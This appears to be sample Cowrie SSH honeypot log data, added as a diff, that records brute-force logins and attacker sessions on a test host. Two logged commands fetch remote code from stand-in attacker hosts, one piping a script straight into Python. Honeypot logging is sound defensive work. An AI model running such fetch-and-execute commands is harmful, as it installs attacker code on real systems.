@@ -1,0 +1,25 @@
+{"eventid": "cowrie.session.connect", "timestamp": "2026-04-30T08:15:32.123456Z", "src_ip": "203.0.113.42", "src_port": 54321, "dst_ip": "192.168.1.1", "dst_port": 2222, "session": "a1b2c3d4e5f6", "protocol": "ssh2"}
+{"eventid": "cowrie.login.attempt", "timestamp": "2026-04-30T08:15:35.234567Z", "src_ip": "203.0.113.42", "username": "root", "password": "admin123", "success": false, "session": "a1b2c3d4e5f6"}
+{"eventid": "cowrie.login.attempt", "timestamp": "2026-04-30T08:15:38.345678Z", "src_ip": "203.0.113.42", "username": "root", "password": "root", "success": false, "session": "a1b2c3d4e5f6"}
+{"eventid": "cowrie.login.attempt", "timestamp": "2026-04-30T08:15:41.456789Z", "src_ip": "203.0.113.42", "username": "root", "password": "", "success": true, "session": "a1b2c3d4e5f6"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-04-30T08:15:50.567890Z", "src_ip": "203.0.113.42", "session": "a1b2c3d4e5f6", "command": "whoami"}
+{"eventid": "cowrie.command.output", "timestamp": "2026-04-30T08:15:50.678901Z", "src_ip": "203.0.113.42", "session": "a1b2c3d4e5f6", "output": "root"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-04-30T08:15:55.789012Z", "src_ip": "203.0.113.42", "session": "a1b2c3d4e5f6", "command": "ls -la"}
+{"eventid": "cowrie.command.output", "timestamp": "2026-04-30T08:15:55.890123Z", "src_ip": "203.0.113.42", "session": "a1b2c3d4e5f6", "output": "total 24\ndrwx------  2 root root 4096 Apr 30 08:00 .\ndrwxr-xr-x 18 root root 4096 Apr 30 08:00 ..\n"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-04-30T08:16:05.901234Z", "src_ip": "203.0.113.42", "session": "a1b2c3d4e5f6", "command": "wget http://malware.example.com/payload.sh"}
+{"eventid": "cowrie.command.output", "timestamp": "2026-04-30T08:16:06.012345Z", "src_ip": "203.0.113.42", "session": "a1b2c3d4e5f6", "output": "--2026-04-30 08:16:06--  http://malware.example.com/payload.sh\nResolving malware.example.com... 198.51.100.1\n"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-04-30T08:16:15.123456Z", "src_ip": "203.0.113.42", "session": "a1b2c3d4e5f6", "command": "sudo su"}
+{"eventid": "cowrie.command.output", "timestamp": "2026-04-30T08:16:15.234567Z", "src_ip": "203.0.113.42", "session": "a1b2c3d4e5f6", "output": ""}
+{"eventid": "cowrie.session.closed", "timestamp": "2026-04-30T08:16:30.345678Z", "src_ip": "203.0.113.42", "session": "a1b2c3d4e5f6", "duration": 60}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-04-30T08:20:10.456789Z", "src_ip": "198.51.100.50", "src_port": 38291, "dst_ip": "192.168.1.1", "dst_port": 2222, "session": "b2c3d4e5f6g7", "protocol": "ssh2"}
+{"eventid": "cowrie.login.attempt", "timestamp": "2026-04-30T08:20:15.567890Z", "src_ip": "198.51.100.50", "username": "admin", "password": "password", "success": false, "session": "b2c3d4e5f6g7"}
+{"eventid": "cowrie.login.attempt", "timestamp": "2026-04-30T08:20:18.678901Z", "src_ip": "198.51.100.50", "username": "admin", "password": "123456", "success": false, "session": "b2c3d4e5f6g7"}
+{"eventid": "cowrie.login.attempt", "timestamp": "2026-04-30T08:20:21.789012Z", "src_ip": "198.51.100.50", "username": "admin", "password": "admin", "success": false, "session": "b2c3d4e5f6g7"}
+{"eventid": "cowrie.session.closed", "timestamp": "2026-04-30T08:20:35.890123Z", "src_ip": "198.51.100.50", "session": "b2c3d4e5f6g7", "duration": 25}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-04-30T09:05:22.901234Z", "src_ip": "192.0.2.88", "src_port": 45678, "dst_ip": "192.168.1.1", "dst_port": 2222, "session": "c3d4e5f6g7h8", "protocol": "ssh2"}
+{"eventid": "cowrie.login.attempt", "timestamp": "2026-04-30T09:05:27.012345Z", "src_ip": "192.0.2.88", "username": "root", "password": "", "success": true, "session": "c3d4e5f6g7h8"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-04-30T09:05:35.123456Z", "src_ip": "192.0.2.88", "session": "c3d4e5f6g7h8", "command": "id"}
+{"eventid": "cowrie.command.output", "timestamp": "2026-04-30T09:05:35.234567Z", "src_ip": "192.0.2.88", "session": "c3d4e5f6g7h8", "output": "uid=0(root) gid=0(root) groups=0(root)"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-04-30T09:05:40.345678Z", "src_ip": "192.0.2.88", "session": "c3d4e5f6g7h8", "command": "curl http://attacker.com/c2.py | python3"}
+{"eventid": "cowrie.command.output", "timestamp": "2026-04-30T09:05:41.456789Z", "src_ip": "192.0.2.88", "session": "c3d4e5f6g7h8", "output": "  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current\n"}
+{"eventid": "cowrie.session.closed", "timestamp": "2026-04-30T09:06:10.567890Z", "src_ip": "192.0.2.88", "session": "c3d4e5f6g7h8", "duration": 48}
